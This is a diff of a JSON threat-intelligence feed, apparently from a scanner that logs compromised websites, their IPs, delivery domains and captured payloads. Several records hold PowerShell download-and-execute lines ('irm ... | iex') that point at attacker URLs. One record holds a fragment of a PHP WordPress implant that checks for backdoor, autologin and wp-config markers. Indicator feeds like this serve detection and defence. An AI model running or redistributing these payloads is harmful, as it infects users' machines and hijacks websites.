@@ -1,5 +1,120 @@
 [
   {
+    "UrlDomain": "plantasmedicinalespara.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "185.250.200.122"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx26b5mu054f0omlx86mwqys",
+    "ScannedAt": "2026-11-29T18:29:17.559000+00:00"
+  },
+  {
+    "UrlDomain": "karammachine.com",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "66.116.233.229"
+    ],
+    "Related": [],
+    "Payload": "$tok='xLa0Ce31jFGphi8e1G9M6pwNrsT3ABoit89u861c42w';$id='16893f793e465d99';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx2635m904ur0omln29qcrx4",
+    "ScannedAt": "2026-11-29T18:23:04.310000+00:00"
+  },
+  {
+    "UrlDomain": "www.albericdervault.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.107.23"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx260oer04s60oml4edpqulx",
+    "ScannedAt": "2026-11-29T18:21:08.686000+00:00"
+  },
+  {
+    "UrlDomain": "xocdiaonline.cards",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/600933c30d8fc133",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29932924",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29932924",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/600933c30d8fc133'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/600933c30d8fc133"
+    ],
+    "ReportId": "cmx25fhkk04710omlyv9mjtgd",
+    "ScannedAt": "2026-11-29T18:04:40.040000+00:00"
+  },
+  {
+    "UrlDomain": "chapadaweek.com.br",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "31.97.165.113"
+    ],
+    "Related": [
+      {
+        "Value": "https://visitveadeiros.com.br/o-que-fazer-no-chapada-week-26/",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/e908ef8a2e398ad4",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=7461e8c0bb505b66188eb183e88b86881ea65d410314faf5",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/e908ef8a2e398ad4'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/e908ef8a2e398ad4"
+    ],
+    "ReportId": "cmx25ep9n04670omlt42m8qfv",
+    "ScannedAt": "2026-11-29T18:04:03.371000+00:00"
+  },
+  {
     "UrlDomain": "suiteshotellescharmilles.com",
     "DeliveryUrl": [
       "cfverification.com"
@@ -8007,196 +8122,5 @@
     ],
     "ReportId": "cmwpddiwu23050omlwlpexkd6",
     "ScannedAt": "2026-11-20T19:26:04.902000+00:00"
-  },
-  {
-    "UrlDomain": "andaluzia-design.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/64c531dea7398e63"
-    ],
-    "IP": [
-      "146.59.209.152"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/64c531dea7398e63')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/64c531dea7398e63"
-    ],
-    "ReportId": "cmwpb5tna22tb0omlxa02r7uu",
-    "ScannedAt": "2026-11-20T18:24:06.578000+00:00"
-  },
-  {
-    "UrlDomain": "saint-maximin-au-coeur.fr",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/a81feb0d517ad569"
-    ],
-    "IP": [
-      "51.91.236.255"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/a81feb0d517ad569')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/a81feb0d517ad569"
-    ],
-    "ReportId": "cmwpb5a4722so0oml24pnntoe",
-    "ScannedAt": "2026-11-20T18:23:41.241000+00:00"
-  },
-  {
-    "UrlDomain": "www.mfaa.it",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/8718dba3c8e47827"
-    ],
-    "IP": [
-      "89.46.107.248"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/8718dba3c8e47827')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/8718dba3c8e47827"
-    ],
-    "ReportId": "cmwpb4wtl22rn0omlxja60ufu",
-    "ScannedAt": "2026-11-20T18:23:24.018000+00:00"
-  },
-  {
-    "UrlDomain": "manager-university.de",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/a7a68d1534d986f1"
-    ],
-    "IP": [
-      "92.205.199.36"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/a7a68d1534d986f1')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/a7a68d1534d986f1"
-    ],
-    "ReportId": "cmwpb4dml22qi0omlny0uum8d",
-    "ScannedAt": "2026-11-20T18:22:59.132000+00:00"
-  },
-  {
-    "UrlDomain": "futureleadersincubator.org",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/6889c497c888f0fe",
-      "https://platform.twitter.com/jot.html"
-    ],
-    "IP": [
-      "192.185.21.174"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/6889c497c888f0fe')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/6889c497c888f0fe"
-    ],
-    "ReportId": "cmwpb3u0022p60omljpi0kl8j",
-    "ScannedAt": "2026-11-20T18:22:33.714000+00:00"
-  },
-  {
-    "UrlDomain": "www.dormireamarsala.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/aff7944081ac3ea9"
-    ],
-    "IP": [
-      "89.46.107.11"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/aff7944081ac3ea9')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/aff7944081ac3ea9"
-    ],
-    "ReportId": "cmwpb3nak22nm0omlq4s9yzvp",
-    "ScannedAt": "2026-11-20T18:22:24.996000+00:00"
-  },
-  {
-    "UrlDomain": "holtnow.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/9430b97dfeaa939b"
-    ],
-    "IP": [
-      "104.21.80.8"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/9430b97dfeaa939b')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/9430b97dfeaa939b"
-    ],
-    "ReportId": "cmwpb2zg322mp0omlpb14eted",
-    "ScannedAt": "2026-11-20T18:21:54.089000+00:00"
-  },
-  {
-    "UrlDomain": "solenejansem.fr",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/ad53dc245f3233fa"
-    ],
-    "IP": [
-      "37.187.142.61"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/ad53dc245f3233fa')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/ad53dc245f3233fa"
-    ],
-    "ReportId": "cmwpb2sso22lz0omlpc7jkg69",
-    "ScannedAt": "2026-11-20T18:21:45.491000+00:00"
-  },
-  {
-    "UrlDomain": "vivamossinviolencia.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/081d30c2e8b12e71"
-    ],
-    "IP": [
-      "74.50.73.66"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/081d30c2e8b12e71')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/081d30c2e8b12e71"
-    ],
-    "ReportId": "cmwpb2fje22iu0oml5nlcwkff",
-    "ScannedAt": "2026-11-20T18:21:28.286000+00:00"
-  },
-  {
-    "UrlDomain": "myhelpper.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/eb7996060e99801d"
-    ],
-    "IP": [
-      "192.185.213.26"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/eb7996060e99801d')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/eb7996060e99801d"
-    ],
-    "ReportId": "cmwpb2cbu22ik0omlvze25amh",
-    "ScannedAt": "2026-11-20T18:21:24.097000+00:00"
   }
 ]
